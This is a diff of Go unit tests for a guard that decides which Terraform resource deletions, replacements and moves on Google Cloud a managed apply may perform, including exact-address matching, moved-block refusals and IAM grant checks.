-// module, prefix or glob shortcut stands in for an address.
-func TestManagedCoverDeleteListIsExactAddresses(t *testing.T) {
-	rc := destroyed(managedKeptFixture["google_storage_bucket"])
-	rc.Address = "module.managed.google_storage_bucket.x[1]"
-	// The entry's identity is the one the plan shows, so nothing below is
-	// refused for the identity: what each of these is about is the address.
-	entry := ApprovalFor(rc)
-	for _, listed := range []string{
-		"module.managed.google_storage_bucket.x[0]",
-		"module.managed.google_storage_bucket",
-		"module.managed.google_storage_bucket.x*",
-		"module.managed.google_storage_bucket.x",
-	} {
-		near := entry
-		near.Address = listed
-		if out := managedTestCover().WithDeleteEntries([]DeleteEntry{near}).NotCovered(managedPlan(rc), nil); len(out) != 1 {
-			t.Errorf("%q listed admits x[1] (%q), want a refusal: an address matches by string equality alone", listed, out)
-		}
-	}
-	if out := managedTestCover().WithDeleteEntries(approving(rc)).NotCovered(managedPlan(rc), nil); len(out) != 0 {
-		t.Fatalf("the exact address listed gives %q, want it covered: the fixture above fails on the address alone", out)
-	}
-}
-
-// TestManagedCoverDeleteListEmptyAdmitsNoDelete: absent and empty are the same
-// thing, and both refuse every delete and every replace however allowed the
-// resource is.
-func TestManagedCoverDeleteListEmptyAdmitsNoDelete(t *testing.T) {
-	rc := destroyed(managedKeptFixture["google_storage_bucket"])
-	for _, allow := range [][]DeleteEntry{nil, {}} {
-		if out := managedTestCover().WithDeleteEntries(allow).NotCovered(managedPlan(rc), nil); len(out) != 1 {
-			t.Errorf("a delete with the list %v gives %q, want one refusal", allow, out)
-		}
-	}
-}
-
-// TestManagedCoverDeleteListIsCopied: the cover holds its own copy of the
-// owner's list, so the list the guard is handed and the list the cover reads
-// cannot drift apart through either of them.
-func TestManagedCoverDeleteListIsCopied(t *testing.T) {
-	rc := destroyed(managedKeptFixture["google_storage_bucket"])
-	allow := approving(rc)
-	c := managedTestCover().WithDeleteEntries(allow)
-	allow[0] = ApprovalFor(destroyed(managedKeptFixture["google_apikeys_key"]))
-	if out := c.NotCovered(managedPlan(rc), nil); len(out) != 0 {
-		t.Fatalf("a delete of the address the cover was handed gives %q, want it covered: the list was not copied", out)
-	}
-}
-
 // TestManagedCoverIsDeletable: the managed cover is the cover a managed apply
-// hands the delete list to, and a value is what it returns — the interface the
-// gate type-asserts for (internal/managed/plan.go).
+// hands the facts and the delete list to, and a value is what it returns — the
+// interface the gate type-asserts for (internal/managed/plan.go).
 func TestManagedCoverIsDeletable(t *testing.T) {
 	var _ Deletable = ManagedCover{}
 	var _ Deletable = managedTestCover()
 	entries := []DeleteEntry{{Address: "x", Before: "type=t id=i"}}
-	d := managedTestCover().WithDeleteEntries(entries)
+	facts := RemovalFacts{People: []string{"user:owner@example.com"}, InFlight: inFlight("fmgd-job", "fmgd-run")}
+	d := managedTestCover().WithDeleteEntries(entries).WithRemovalFacts(facts)
 	if !slices.Equal(d.(ManagedCover).AllowDelete, entries) {
 		t.Error("WithDeleteEntries did not hand the cover the list it was given")
 	}
+	if !slices.Equal(d.(ManagedCover).Facts.People, facts.People) || !slices.Equal(d.(ManagedCover).Facts.InFlight, facts.InFlight) {
+		t.Error("WithRemovalFacts did not hand the cover the facts it was given")
+	}
 	if !slices.Equal(d.(ManagedCover).Projects, managedTestCover().Projects) {
-		t.Error("WithDeleteEntries changed the cover's own inputs: it is the cover with a list added, and nothing else")
+		t.Error("the two With methods changed the cover's own inputs: each is the cover with one input added, and nothing else")
 	}
 }
 
-// TestManagedCoverRefusesAMovedDeleteUnderAListedAddress: the delete list
-// names addresses, and a moved block puts another address's object under a
-// listed one. The plan terraform writes for `moved { from = A, to = B }` with
-// B in neither state nor configuration is address=B, previous_address=A,
+// TestManagedCoverRefusesAMovedRemoval: the object a removal takes away is the
+// one in before, and a moved block puts another address's object under this
+// one. The plan terraform writes for `moved { from = A, to = B }` with B in
+// neither state nor configuration is address=B, previous_address=A,
 // actions=[delete], action_reason=delete_because_no_move_target, with A's
-// object in before — so with B listed, A would be deleted. Refused for the
-// move, whatever the resource; and a moved replace in either order, whose
+// object in before — so B's own class would be read for A's object. Refused for
+// the move, whatever the resource; and a moved replace in either order, whose
 // reason is no delete_because_*, refused by previous_address alone.
-func TestManagedCoverRefusesAMovedDeleteUnderAListedAddress(t *testing.T) {
+func TestManagedCoverRefusesAMovedRemoval(t *testing.T) {
 	p, err := parsePlan([]byte(movedDeletePlanJSON))
 	if err != nil {
 		t.Fatal(err)
 	}
 	moved := p.ResourceChanges[0]
-	// A resource the cover would admit at its own address, so the move is
-	// the only reason left to refuse it.
-	moved.Change.Before = destroyed(managedKeptFixture["google_storage_bucket"]).Change.Before
+	// A resource the cover would admit at its own address, so the move is the
+	// only reason left to refuse it.
+	moved.Change.Before = destroyed(managedKeptFixture["google_cloud_run_v2_job"]).Change.Before
 	for name, mut := range map[string]func(*ResourceChange){
 		"the no-move-target delete": func(*ResourceChange) {},
 		"a moved replace, delete first": func(rc *ResourceChange) {
@@ -2116,28 +2108,29 @@ func TestManagedCoverRefusesAMovedDeleteUnderAListedAddress(t *testing.T) {
 		t.Run(name, func(t *testing.T) {
 			rc := moved
 			mut(&rc)
-			c := managedTestCover().WithDeleteEntries(approving(rc))
-			out := c.NotCovered(managedPlan(rc), nil)
-			if len(out) != 1 || !strings.Contains(out[0], "moved here from") {
-				t.Fatalf("a moved removal under a listed address gives %q, want it refused for the move", out)
+			if _, c := gateOn(rc, RemovalFacts{}).refused(t, name); !strings.Contains(c, "moved here from") {
+				t.Fatalf("a moved removal gives %q, want it refused for the move", c)
 			}
 		})
 	}
 	// The control: the same change at its own address — no previous_address,
-	// no move reason — is admitted, so the refusals above are the move's.
+	// no move reason — is admitted, so the refusals above are the move's. The
+	// subject is the job fixture's own removed object, which the cover admits
+	// at its own address (TestManagedCoverAdmitsTheKeptTypes).
 	own := moved
+	own.Type, own.Address = "google_cloud_run_v2_job", "module.managed.google_cloud_run_v2_job.this"
 	own.PreviousAddress, own.ActionReason = "", ""
-	if out := managedTestCover().WithDeleteEntries(approving(own)).NotCovered(managedPlan(own), nil); len(out) != 0 {
+	own.Change = destroyed(managedKeptFixture["google_cloud_run_v2_job"]).Change
+	if out := managedTestCover().NotCovered(managedPlan(own), nil); len(out) != 0 {
 		t.Fatalf("the same delete without the move gives %q, want it covered", out)
 	}
 }
 
-// TestManagedCoverAdmitsTheListedAddressOwnRemovals: the reasons that delete
-// the listed address's own object — its configuration went away, or its count
-// or for_each — and a deposed object of the listed address, judged on its own
-// before like any other delete; a previous_address equal to the address is not
-// a move.
-func TestManagedCoverAdmitsTheListedAddressOwnRemovals(t *testing.T) {
+// TestManagedCoverAdmitsTheAddresssOwnRemovals: the reasons that delete the
+// address's own object — its configuration went away, or its count or for_each
+// — and a deposed object of the address, judged on its own before like any
+// other delete; a previous_address equal to the address is not a move.
+func TestManagedCoverAdmitsTheAddresssOwnRemovals(t *testing.T) {
 	cases := map[string]func(*ResourceChange){
 		"previous_address is the address": func(rc *ResourceChange) { rc.PreviousAddress = rc.Address },
 		"a deposed object":                func(rc *ResourceChange) { rc.Deposed = "00000001" },
@@ -2153,40 +2146,63 @@ func TestManagedCoverAdmitsTheListedAddressOwnRemovals(t *testing.T) {
 	}
 	for name, mut := range cases {
 		t.Run(name, func(t *testing.T) {
-			rc := destroyed(managedKeptFixture["google_storage_bucket"])
+			rc := destroyed(managedKeptFixture["google_cloud_run_v2_job"])
 			mut(&rc)
-			c := managedTestCover().WithDeleteEntries(approving(rc))
-			if out := c.NotCovered(managedPlan(rc), nil); len(out) != 0 {
-				t.Fatalf("a listed removal of the address's own object gives %q, want it covered", out)
+			if out := managedTestCover().NotCovered(managedPlan(rc), nil); len(out) != 0 {
+				t.Fatalf("a removal of the address's own object gives %q, want it covered", out)
 			}
 		})
 	}
 }
 
-// TestManagedCoverJudgesADeposedObjectOnItsOwnBefore: a deposed object of a
-// listed address is the address's own, and it is judged on the resource in its
-// own before — a deposed bucket outside the managed prefix is refused although
-// the address is listed and its current object would be admitted.
+// TestManagedCoverJudgesADeposedObjectOnItsOwnBefore: a deposed object of an
+// address is the address's own, and it is judged on the resource in its own
+// before — a deposed job outside the managed prefix is refused although the
+// address's current object would be admitted.
 func TestManagedCoverJudgesADeposedObjectOnItsOwnBefore(t *testing.T) {
-	rc := destroyed(managedKeptFixture["google_storage_bucket"])
+	rc := destroyed(managedKeptFixture["google_cloud_run_v2_job"])
 	rc.Deposed = "00000001"
 	rc.Change.Before = map[string]any{"name": "fugaro-runs-proj-1"}
-	c := managedTestCover().WithDeleteEntries(approving(rc))
-	out := c.NotCovered(managedPlan(rc), nil)
+	out := managedTestCover().NotCovered(managedPlan(rc), nil)
 	if len(out) != 1 || !strings.Contains(out[0], "outside the managed prefix") {
-		t.Fatalf("a listed deposed delete of a bucket outside the prefix gives %q, want the prefix rule", out)
+		t.Fatalf("a deposed delete of a job outside the prefix gives %q, want the prefix rule", out)
 	}
 }
 
-// TestManagedCoverRefusesAnUnknownRemovalReason: a delete or replace reason
-// the managed rule has not read — one a later terraform adds — is refused
-// rather than read as a removal of the address's own object.
-func TestManagedCoverRefusesAnUnknownRemovalReason(t *testing.T) {
-	rc := destroyed(managedKeptFixture["google_storage_bucket"])
+// TestManagedCoverWarnsAboutAnUnknownRemovalReason: a delete or replace reason
+// the managed rule has not read — one a later terraform adds — is recorded and
+// warned about rather than read as a removal of the address's own object, and
+// the resource is judged underneath it all the same.
+func TestManagedCoverWarnsAboutAnUnknownRemovalReason(t *testing.T) {
+	rc := destroyed(managedKeptFixture["google_cloud_run_v2_job"])
 	rc.ActionReason = "delete_because_something_new"
-	c := managedTestCover().WithDeleteEntries(approving(rc))
-	out := c.NotCovered(managedPlan(rc), nil)
-	if len(out) != 1 || !strings.Contains(out[0], "action_reason delete_because_something_new") {
-		t.Fatalf("an unknown removal reason gives %q, want it refused", out)
+	integrity, content := managedTestCover().NotCoveredSplit(managedPlan(rc), nil)
+	if len(integrity) != 0 {
+		t.Fatalf("an unknown removal reason gives the integrity refusals %q, want none: the class admits the removal", integrity)
+	}
+	if len(content) != 1 || !strings.Contains(content[0], "action_reason delete_because_something_new") {
+		t.Fatalf("an unknown removal reason is warned about with %q, want the action_reason named", content)
+	}
+}
+
+// TestManagedCoverRefusesADeleteOfAGrantOnAnAccountOutsideTheManagedProject:
+// once rule 1 admits the removal — this grant names one of Fugaro's OWN service
+// accounts, so it is recreatable — the resource chain is read on the removed
+// view all the same, and the account the grant is ON is refused when it does not
+// carry the prefix: a removal is judged by the resource as well as by what it
+// deletes, exactly as a create is.
+func TestManagedCoverRefusesADeleteOfAGrantOnAnAccountOutsideTheManagedProject(t *testing.T) {
+	rc := destroyed(managedKeptFixture["google_service_account_iam_member"])
+	rc.Change.Before = map[string]any{
+		"id":                 "projects/proj-1/serviceAccounts/123456789-compute@developer.gserviceaccount.com/roles/iam.serviceAccountUser",
+		"service_account_id": "projects/proj-1/serviceAccounts/123456789-compute@developer.gserviceaccount.com",
+		"member":             "serviceAccount:" + DeployerAccountID + "@proj-1.iam.gserviceaccount.com",
+		"role":               "roles/iam.serviceAccountUser"}
+	if RemovalClass(rc, nil) != ClassRecreatable {
+		t.Fatalf("a grant to %s is %s, and this test needs a removal rule 1 admits", DeployerAccountID, RemovalClass(rc, nil))
+	}
+	out := managedTestCover().NotCovered(managedPlan(rc), nil)
+	if len(out) != 1 || !strings.Contains(out[0], "not a service account of the managed project") {
+		t.Fatalf("a delete of a grant on the default compute account gives %q, want the account rule", out)
 	}
 }
